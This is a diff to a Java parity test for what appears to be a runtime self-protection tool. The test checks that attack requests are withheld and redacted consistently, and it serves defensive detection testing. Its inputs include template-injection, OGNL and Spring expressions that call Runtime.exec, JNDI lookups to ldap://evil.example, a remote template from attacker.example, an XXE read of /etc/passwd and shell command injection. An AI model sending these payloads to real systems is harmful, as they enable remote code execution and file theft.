@@ -104,7 +104,8 @@ final class DecisionInputParityTest {
         () -> assertWithheld("request_template_parameter", "Execute", get("/api/render")
             .with("templateBody", "<#assign ex=\"freemarker.template.utility.Execute\"?new()> ${ex(\"id\")}")),
         () -> assertWithheld("request_template_source", "attacker", get("/rest/tinymce/1/macro/preview")
-            .with("template", "https://attacker.example/poc.vm").with("bundle", "attacker")),
+            .with("template", "https://attacker.example/poc.vm").with("bundle", "attacker")
+            .with("macro", "{\"_template\":\"../attacker.vm\"}")),
         () -> assertWithheld("request_expression_header", "Runtime",
             get("/functionRouter").header("spring.cloud.function.routing-expression", EXEC)),
         () -> assertWithheld("request_expression_parameter", "Runtime", get("/index.action")
@@ -115,6 +116,9 @@ final class DecisionInputParityTest {
         () -> assertWithheld("request_expression_path", "Runtime",
             get("/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%7D/")),
         () -> assertWithheld("request_jndi_lookup", "evil", get("/app/ping").with("q", JNDI).header("x-api-version", JNDI)),
+        // The rule reads "url]" as "url", and so does what is withheld.
+        () -> assertWithheld("request_jndi_lookup", "evil", get("/h2-console/x")
+            .with("driver", "javax.naming.InitialContext").with("url]", "ldap://evil.example/a")),
         () -> assertWithheld("request_xxe_payload", "passwd", get("/solr/demo/select").with("defType", "xmlparser")
             .with("q", "<?xml version=\"1.0\"?><!DOCTYPE m [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><m>&x;</m>")),
         () -> assertWithheld("request_typed_parameter_deserialization", "aced0005", get("/api/jsonws/invoke")
@@ -139,19 +143,43 @@ final class DecisionInputParityTest {
   }
 
   @Test
+  void severalValuesOfAParameterAreToldTheSame() {
+    String named = assertSameRequest("request_debug_process_launch",
+        post("/app/rest/debug/processes").with("exePath", "touch /tmp/x", "", "touch /tmp/y"));
+    assertTrue(named.contains("\"exePath\":\"[redacted]\""), named);
+
+    String read = assertSameRequest("request_jndi_lookup", get("/app/ping").with("q", JNDI, "", "plain", JNDI));
+    assertTrue(read.contains("\"q\":\"[redacted],,plain,[redacted]\""), read);
+  }
+
+  @Test
+  void aRequestThatGoesOnWithARejectedTokenIsToldTheSame() {
+    Request request = get("/de2api/user/info").header("x-de-token", "eyJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjF9.c2lnbmF0dXJl");
+    OhMyRaspHooks.beforeDataEaseFilterContinuation("token rejected", request);
+    String primary = broker.evaluated.getAndSet("");
+    BackportHooks.beforeHttpRequest(request);
+    try {
+      BackportHooks.beforeDataEaseFilterContinuation("token rejected", request);
+    } finally {
+      BackportHooks.afterHttpRequest();
+    }
+    assertTrue(primary.contains("request_jwt_verification_failure"), primary);
+    assertEquals(requestOf(primary), requestOf(broker.evaluated.get()));
+  }
+
+  @Test
   void aSinksFindingIsToldTheSame() {
     String several = assertSameRequest("command", get("/app/ping").with("host", "10.0.0.1", "127.0.0.1; id"), PING);
     assertTrue(several.contains("\"parameters\":{\"page\":\"2\",\"host\":\"10.0.0.1,127.0.0.1; id\"}"), several);
 
-    for (String field : List.of("host", "password")) {
+    for (String field : List.of("host", "cmd", "password")) {
       Request form = form("/app/ping").with("note", "hunter2-Secret").with(field, "127.0.0.1; id");
       String told = assertSameRequest("command", form, PING);
       assertTrue(told.contains("\"parameters\":{}"), told);
       String primary = input(onPrimary(form, PING));
       assertEquals(primary, input(onBackport(form, PING)));
-      assertEquals("host".equals(field)
-          ? "input_field=host, input_value=127.0.0.1; id, operand=[redacted] 24 chars"
-          : "input_field=[redacted] input_value=[redacted], operand=[redacted] 24 chars", primary);
+      assertEquals("input_field=" + field + ", input_value=" + ("password".equals(field) ? "[redacted]" : "127.0.0.1; id")
+          + ", operand=command, 24 chars", primary);
     }
   }
 
@@ -260,7 +288,7 @@ final class DecisionInputParityTest {
     }
 
     private static String encoded(String text) {
-      return URLEncoder.encode(text, StandardCharsets.UTF_8).replace("+", "%20");
+      return URLEncoder.encode(text, StandardCharsets.UTF_8);
     }
 
     public String getMethod() { return method; }
